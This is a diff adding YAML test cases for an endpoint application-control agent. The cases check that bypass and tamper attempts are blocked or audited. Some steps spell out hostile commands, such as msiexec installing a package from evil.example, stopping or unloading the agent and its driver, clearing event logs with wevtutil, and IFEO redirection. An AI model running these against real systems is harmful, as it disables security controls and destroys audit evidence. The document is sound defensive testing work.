+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Drop portable python.exe in %USERPROFILE% and execute python -c 'print(1)'"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { interpreter: python } }
+
+  # ---------------------------------------------------------------------------
+  # 9. Trust-source & Installer abuse (AT-19)
+  # ---------------------------------------------------------------------------
+  - id: BYP-trust-01
+    title: MSI custom action dropping untrusted executable outside installer trust boundary
+    category: trust_sources
+    threat_ids: [T-engine-12]
+    technique: T1218.007
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run fixture MSI whose custom action drops and launches an unsigned EXE in %TEMP%"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { installer_chain_blocked: true } }
+
+  - id: BYP-trust-02
+    title: Trusted updater fetching unsigned attacker payload blocked by updater rules
+    category: trust_sources
+    threat_ids: [T-engine-12]
+    technique: T1195
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Simulate updater downloading unsigned binary not matching updater signature rule"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { updater_sig_mismatch: true } }
+
+  - id: BYP-trust-03
+    title: Trusted parent process spawning disallowed cmd.exe child
+    category: trust_sources
+    threat_ids: [T-engine-13]
+    technique: T1059.003
+    requires_driver: true
+    tracking_issues: ["#111"]
+    preconditions: { policy_fixture: parent-child-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Spawn cmd.exe from trusted document-viewer fixture where only specific children are allowed"]
+    expected: { outcome: blocked, event_type: process.blocked, fields: { parent_rule_enforced: true } }
+
+  - id: BYP-trust-04
+    title: Parent PID spoofing defeated by kernel CreatingThreadId creator attribution
+    category: trust_sources
+    threat_ids: [T-engine-13]
+    technique: T1134.004
+    requires_driver: true
+    tracking_issues: ["#111"]
+    pure_rust_check: abi_reparented_process_flagged
+    preconditions: { policy_fixture: parent-child-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Launch child with PROC_THREAD_ATTRIBUTE_PARENT_PROCESS spoofed to a trusted parent"]
+    expected: { outcome: blocked, event_type: process.blocked, fields: { reparented: true } }
+
+  - id: BYP-trust-05
+    title: Standard user taking ownership of file does not gain owner-based trust
+    category: trust_sources
+    threat_ids: [T-engine-11]
+    technique: T1222
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: owner-trust-enforce, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Create file owned by standard user and attempt execution under admin-owner rule"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { owner_is_admin: false } }
+
+  - id: BYP-trust-06
+    title: msiexec installing remote package from http:// URL blocked
+    category: trust_sources
+    threat_ids: [T-script-08]
+    technique: T1218.007
+    requires_driver: false
+    pure_rust_check: packaged_appinstaller_remote_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke msiexec /i http://evil.example/pkg.msi and remote .appinstaller URI"]
+    expected: { outcome: blocked, event_type: installer.blocked, fields: { remote_uri: true } }
+
+  - id: BYP-trust-07
+    title: In-place overwrite of admin-owned user-writable file revokes owner trust
+    category: trust_sources
+    threat_ids: [T-engine-11]
+    technique: T1222
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: owner-trust-enforce, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Overwrite admin-owned file with permissive DACL in place and attempt execution"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { dacl_user_writable: true } }
+
+  # ---------------------------------------------------------------------------
+  # 10. Tamper resistance (AT-06, AT-09, AT-10, AT-13, AT-14, #220/#222)
+  # ---------------------------------------------------------------------------
+  - id: BYP-tamper-01
+    title: Service stop, kill, and suspend resisted and revived by watchdog
+    category: tamper
+    threat_ids: [T-agent-10, T-agent-06, T-health-01, T-health-04, T-health-06, T-driver-04]
+    technique: T1562.001
+    requires_driver: true
+    tracking_issues: ["#111"]
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Attempt sc stop PalisadeAgent, taskkill /f, and thread suspend without unlock token"]
+    expected: { outcome: blocked, event_type: tamper.service.blocked, fields: { revived: true } }
+
+  - id: BYP-tamper-02
+    title: Driver unload (fltmc unload) and volume instance detach refused in release build
+    category: tamper
+    threat_ids: [T-driver-02]
+    technique: T1562.001
+    requires_driver: true
+    tracking_issues: ["#110"]
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Run fltmc unload palisade and fltmc detach palisade C: as local admin"]
+    expected: { outcome: blocked, event_type: tamper.driver.unload_refused, fields: { driver: palisade } }
+
+  - id: BYP-tamper-03
+    title: Registry edits to agent/driver service keys and start type reverted and logged
+    category: tamper
+    threat_ids: [T-agent-05, T-driver-02]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Edit HKLM\\SYSTEM\\CurrentControlSet\\Services\\PalisadeAgent\\Start to 4"]
+    expected: { outcome: blocked, event_type: tamper.registry.reverted, fields: { key: PalisadeAgent } }
+
+  - id: BYP-tamper-04
+    title: Policy cache delete, modify, and anti-rollback record tampering detected
+    category: tamper
+    threat_ids: [T-cache-02, T-cache-05, T-cache-08]
+    technique: T1562.001
+    requires_driver: false
+    pure_rust_check: bootcache_usn_invalidation_and_tamper
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Modify or delete cached policy/boot-cache file and verify tamper event + emergency fallback"]
+    expected: { outcome: blocked, event_type: tamper.policy.rollback_suspected, fields: { mac_failed: true } }
+
+  - id: BYP-tamper-06
+    title: Image File Execution Options (IFEO) debugger redirect on agent binary blocked
+    category: tamper
+    threat_ids: [T-agent-05]
+    technique: T1546.012
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Write Debugger value under IFEO\\palisade-agent.exe"]
+    expected: { outcome: blocked, event_type: tamper.ifeo.blocked, fields: { target: palisade-agent.exe } }
+
+  - id: BYP-tamper-07
+    title: Named pipe squatting rejected by FIRST_PIPE_INSTANCE and server identity check
+    category: tamper
+    threat_ids: [T-tray-02]
+    technique: T1557
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Pre-create \\\\.\\pipe\\palisade-agent as standard user and verify tray refuses connection"]
+    expected: { outcome: blocked, event_type: tamper.ipc.pipe_squat, fields: { server_verified: false } }
+
+  - id: BYP-tamper-08
+    title: Unsigned IPC caller attempting privileged verb refused
+    category: tamper
+    threat_ids: [T-agent-02, T-cli-02, T-driver-01]
+    technique: T1059
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Connect to agent IPC pipe from unsigned helper binary and invoke privileged verb"]
+    expected: { outcome: blocked, event_type: tamper.ipc.untrusted_caller, fields: { signed: false } }
+
+  - id: BYP-tamper-09
+    title: Removal of deployed OS-native policy detected and re-deployed
+    category: tamper
+    threat_ids: [T-native-02]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Delete unsigned native policy file and verify agent detects drift and re-deploys"]
+    expected: { outcome: audited, event_type: tamper.detected, fields: { native_redeployed: true } }
+
+  - id: BYP-tamper-10
+    title: Event log channel clear or disable raises tamper event; local spool preserves copy
+    category: tamper
+    threat_ids: [T-native-03, T-events-01, T-events-07]
+    technique: T1070.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Clear Palisade/Operational and CodeIntegrity channels via wevtutil cl"]
+    expected: { outcome: audited, event_type: tamper.eventlog.cleared, fields: { buffer_intact: true } }
+
+  - id: BYP-tamper-11
+    title: IPC caller PID reuse defeated by pinned process handle and creation-time check
+    category: tamper
+    threat_ids: [T-agent-03]
+    technique: T1134
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Verify caller handle remains pinned across IPC call lifetime and creation time is verified"]
+    expected: { outcome: blocked, event_type: tamper.ipc.pid_reuse, fields: { handle_pinned: true } }
+
+  - id: BYP-tamper-12
+    title: Agent/watchdog binary tampering in install directory detected and restored
+    category: tamper
+    threat_ids: [T-agent-04, T-health-02, T-health-03]
+    technique: T1554
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Modify binary in %ProgramFiles%\\Palisade and verify integrity check fails and restores verified copy"]
+    expected: { outcome: blocked, event_type: tamper.binary.modified, fields: { restored: true } }
+
+  - id: BYP-tamper-13
+    title: Privileged local CLI unlock action emits high-priority hash-chained audit event
+    category: tamper
+    threat_ids: [T-agent-07, T-cli-04]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Redeem single-use unlock token via pal CLI and inspect local hash-chained event buffer"]
+    expected: { outcome: audited, event_type: tamper.unlock.used, fields: { chain_verified: true } }
+
+  - id: BYP-tamper-14
+    title: Crafted malformed PE input does not crash agent (catch_unwind fails closed)
+    category: tamper
+    threat_ids: [T-agent-12]
+    technique: T1499
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Drop fuzzed/malformed PE bytes in %TEMP% and trigger identity scan"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { identity_unknown: true } }
+
+  - id: BYP-tamper-15
+    title: Multi-session host isolates per-user tray activity by SID and session ID
+    category: tamper
+    threat_ids: [T-tray-05]
+    technique: T1087
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Query My Activity from session A and verify session B events are never returned"]
+    expected: { outcome: blocked, event_type: ipc.filtered, fields: { cross_session_leak: false } }
+
+  - id: BYP-tamper-16
+    title: CLI password brute force triggers lockout after 3 failed attempts
+    category: tamper
+    threat_ids: [T-cli-01, T-cli-07]
+    technique: T1110
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Submit 3 invalid CLI passwords via stdin and verify 4th attempt is locked out with cli.locked event"]
+    expected: { outcome: blocked, event_type: cli.locked, fields: { lockout_active: true } }
+
+  - id: BYP-tamper-17
+    title: Tampering or truncating local HMAC-chained event spool detected on verification
+    category: tamper
+    threat_ids: [T-events-02, T-events-03, T-ingest-04]
+    technique: T1070
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Alter one byte or delete mid-chain record in local spool and run chain verification"]
+    expected: { outcome: blocked, event_type: tamper.events.chain_broken, fields: { gap_detected: true } }
+
+  - id: BYP-tamper-18
+    title: Low-priority event flood cannot evict tamper events from local buffer
+    category: tamper
+    threat_ids: [T-events-06]
+    technique: T1499
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Emit high-volume allow events alongside tamper event while offline; confirm tamper event survives"]
+    expected: { outcome: audited, event_type: tamper.preserved, fields: { tamper_dropped: false } }
+
+  - id: BYP-tamper-19
+    title: Remote SMB named-pipe client rejected by PIPE_REJECT_REMOTE_CLIENTS
+    category: tamper
+    threat_ids: [T-agent-02]
+    technique: T1021.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt remote connection to \\\\host\\pipe\\palisade-agent"]
+    expected: { outcome: blocked, event_type: tamper.ipc.remote_rejected, fields: { remote: true } }
+
+  - id: BYP-tamper-20
+    title: Agent uninstall (msiexec /x) without valid UNLOCK_TOKEN blocked
+    category: tamper
+    threat_ids: [T-agent-17]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Run msiexec /x {PalisadeProductCode} without UNLOCK_TOKEN"]
+    expected: { outcome: blocked, event_type: uninstall.blocked, fields: { token_present: false } }
+
+  # ---------------------------------------------------------------------------
+  # 11. Clock rollback (AT-08, ISM-0988)
+  # ---------------------------------------------------------------------------
+  - id: BYP-clock-01
+    title: Setting wall clock backward does not revive expired exception or boot-cache entry
+    category: clock_rollback
+    threat_ids: [T-agent-15]
+    technique: T1070.006
+    requires_driver: false
+    pure_rust_check: clock_rollback_expiry_final
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Let time-boxed exception expire, roll wall clock back 2 hours, and re-evaluate"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { expired_stays_expired: true } }
+
+  - id: BYP-clock-02
+    title: Offline clock adjustment while stopped cannot open scheduled grant early
+    category: clock_rollback
+    threat_ids: [T-agent-15]
+    technique: T1070.006
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Advance clock offline before next server check-in and verify scheduled grant stays closed"]
+    expected: { outcome: blocked, event_type: tamper.clock.skew, fields: { offline_grant_closed: true } }
+
+  - id: BYP-clock-03
+    title: Spoofed NTP/time source triggers skew latch and tamper.clock.skew
+    category: clock_rollback
+    threat_ids: [T-agent-15]
+    technique: T1070.006
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Inject > 1 hour clock jump relative to anchored server time"]
+    expected: { outcome: audited, event_type: tamper.clock.skew, fields: { skew_latched: true } }
+
+  - id: BYP-clock-04
+    title: Single-use override code cannot be replayed after wall-clock rollback
+    category: clock_rollback
+    threat_ids: [T-agent-15]
+    technique: T1070.006
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Redeem single-use OTP code, roll clock back, and attempt second redemption"]
+    expected: { outcome: blocked, event_type: override.replay_rejected, fields: { single_use: true } }
+
+  - id: BYP-clock-05
+    title: Resetting protected time-floor state raises tamper event and fails closed
+    category: clock_rollback
+    threat_ids: [T-cache-07]
+    technique: T1070.006
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Delete or corrupt persisted monotonic time-floor record"]
+    expected: { outcome: blocked, event_type: tamper.clock.floor_tampered, fields: { closed_direction: true } }
+
+  # ---------------------------------------------------------------------------
+  # 12. Safe mode boot (AT-11, #113)
+  # ---------------------------------------------------------------------------
+  - id: BYP-boot-01
+    title: Safe mode boot preserves configured enforcement and reports SafeModeBoot event
+    category: safe_mode
+    threat_ids: [T-agent-16]
+    technique: T1562.009
+    requires_driver: false
+    pure_rust_check: safe_mode_enforcement_and_alert
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Boot endpoint in Safe Mode (Minimal) and verify native CI enforcement + SafeModeBoot alert"]
+    expected: { outcome: blocked, event_type: tamper.boot.safe_mode, fields: { native_enforcing: true } }
+
+  # ---------------------------------------------------------------------------
+  # 13. Policy & Update integrity (AT-06, AT-07, AT-17)
+  # ---------------------------------------------------------------------------
+  - id: BYP-policy-01
+    title: Tampered or wrong-tenant/wrong-target policy bundle rejected before parsing
+    category: policy_integrity
+    threat_ids: [T-cache-01, T-cache-02, T-agent-01]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Feed bit-flipped and cross-tenant signed policy bundles to bundle verifier"]
+    expected: { outcome: blocked, event_type: policy.verify_failed, fields: { rejected: true } }
+
+  - id: BYP-policy-02
+    title: Active bundle corruption triggers bounded N-1 fallback and critical alert
+    category: policy_integrity
+    threat_ids: [T-cache-03, T-cache-10]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Corrupt active bundle on disk while valid previous bundle exists"]
+    expected: { outcome: audited, event_type: policy.lkg_loaded, fields: { severity: critical } }
+
+  - id: BYP-policy-03
+    title: Replaying an older signed policy bundle rejected by anti-rollback record
+    category: policy_integrity
+    threat_ids: [T-cache-03]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Replay signed policy version N-1 after version N was activated"]
+    expected: { outcome: blocked, event_type: policy.rollback_rejected, fields: { anti_rollback: true } }
+
+  - id: BYP-policy-04
+    title: Unauthorized third-party supplemental native policy detected and rejected
+    category: policy_integrity
+    threat_ids: [T-native-01]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Deploy rogue supplemental policy signed by non-Palisade key"]
+    expected: { outcome: blocked, event_type: tamper.native.unknown_policy, fields: { signed_base: true } }
+
+  - id: BYP-policy-05
+    title: Pre-deployment linter prevents boot-breaking native policy missing OS baseline
+    category: policy_integrity
+    threat_ids: [T-native-05]
+    technique: T1499
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Attempt to compile enforce policy omitting boot-critical OS drivers"]
+    expected: { outcome: blocked, event_type: policy.lint_failed, fields: { boot_safety: true } }
+
+  - id: BYP-policy-06
+    title: Redeploying older native policy binary detected against expected version
+    category: policy_integrity
+    threat_ids: [T-native-02, T-cache-03]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Replace deployed native binary with older version and run agent reconciliation"]
+    expected: { outcome: audited, event_type: tamper.native.version_mismatch, fields: { redeployed: true } }
+
+  - id: BYP-update-01
+    title: Tampered update metadata or wrong publisher SPKI pin refused
+    category: update_integrity
+    threat_ids: [T-update-01, T-update-05]
+    technique: T1195.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Serve update package with forged TUF metadata or unpinned Authenticode signer"]
+    expected: { outcome: blocked, event_type: update.rejected, fields: { tuf_verified: false } }
+
+  - id: BYP-update-02
+    title: Rollback update metadata refused without signed allow_downgrade and unlock token
+    category: update_integrity
+    threat_ids: [T-update-02]
+    technique: T1195.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Replay older TUF targets/snapshot version to update client"]
+    expected: { outcome: blocked, event_type: update.rollback_rejected, fields: { monotonic: true } }
+
+  - id: BYP-update-03
+    title: Expired timestamp metadata (freeze attack) rejected with update.metadata_stale
+    category: update_integrity
+    threat_ids: [T-update-03]
+    technique: T1195.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Serve expired TUF timestamp metadata to update client"]
+    expected: { outcome: blocked, event_type: update.metadata_stale, fields: { expired: true } }
+
+  - id: BYP-update-04
+    title: Staged update package swapped before install rejected by pre-install re-verification
+    category: update_integrity
+    threat_ids: [T-update-04, T-update-09]
+    technique: T1195.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Swap staged MSI bytes between download verification and installer launch"]
+    expected: { outcome: blocked, event_type: update.hash_mismatch, fields: { pre_install_check: true } }
+
+  - id: BYP-update-05
+    title: Endless-data attack on update metadata or artefact aborted at signed length limit
+    category: update_integrity
+    threat_ids: [T-update-07]
+    technique: T1499
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Stream bytes exceeding signed target length from untrusted mirror"]
+    expected: { outcome: blocked, event_type: update.size_exceeded, fields: { aborted: true } }
+
+  - id: BYP-update-06
+    title: Failed post-install health check rolls back faulty update cleanly
+    category: update_integrity
+    threat_ids: [T-update-08]
+    technique: T1499
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Inject post-install health failure and verify automatic rollback"]
+    expected: { outcome: audited, event_type: update.rolled_back, fields: { healthy_restored: true } }
+
+  # ---------------------------------------------------------------------------
+  # 14. Kernel driver & BYOVD controls (AT-10, AT-12, #105, #113)
+  # ---------------------------------------------------------------------------
+  - id: BYP-drv-01
+    title: Unknown minifilter registered above Palisade altitude flagged as coexistence conflict
+    category: kernel_drivers
+    threat_ids: [T-driver-03]
+    technique: T1562.001
+    requires_driver: true
+    tracking_issues: ["#110"]
+    pure_rust_check: coexistence_unknown_higher_altitude
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Register unknown minifilter at altitude 375000 above Palisade and enumerate filters"]
+    expected: { outcome: audited, event_type: health.coexistence_conflict, fields: { potential_conflict: true } }
+
+  - id: BYP-drv-02
+    title: Crafted overly long or cyclic path handled boundedly without driver hang
+    category: kernel_drivers
+    threat_ids: [T-driver-06]
+    technique: T1499
+    requires_driver: true
+    tracking_issues: ["#110"]
+    pure_rust_check: abi_overlong_path_bounded
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Submit >512-byte path and deep reparse loop against ABI framing and path normaliser"]
+    expected: { outcome: blocked, event_type: driver.path_rejected, fields: { bounded: true } }
+
+  - id: BYP-drv-03
+    title: Verdict timeout flood follows fail_safe vs fail_secure policy and raises alert
+    category: kernel_drivers
+    threat_ids: [T-driver-07, T-agent-11]
+    technique: T1499
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    pure_rust_check: fallback_fail_secure_timeout_denies
+    preconditions: { policy_fixture: fail-secure-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Exhaust verdict timeout budget under fail_secure and verify uncached images are denied + alert raised"]
+    expected: { outcome: blocked, event_type: driver.verdict_timeout, fields: { failure_mode: fail_secure } }
+
+  - id: BYP-drv-04
+    title: Known-vulnerable signed test driver blocked by driver blocklist and HVCI static checks
+    category: kernel_drivers
+    threat_ids: [T-driver-10]
+    technique: T1068
+    requires_driver: false
+    pure_rust_check: driver_hvci_and_filepath_policy_check
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Attempt to load test-signed driver hash on vulnerable driver blocklist and validate driver policy rules"]
+    expected: { outcome: blocked, event_type: driver.blocked, fields: { ism: ISM-1659 } }
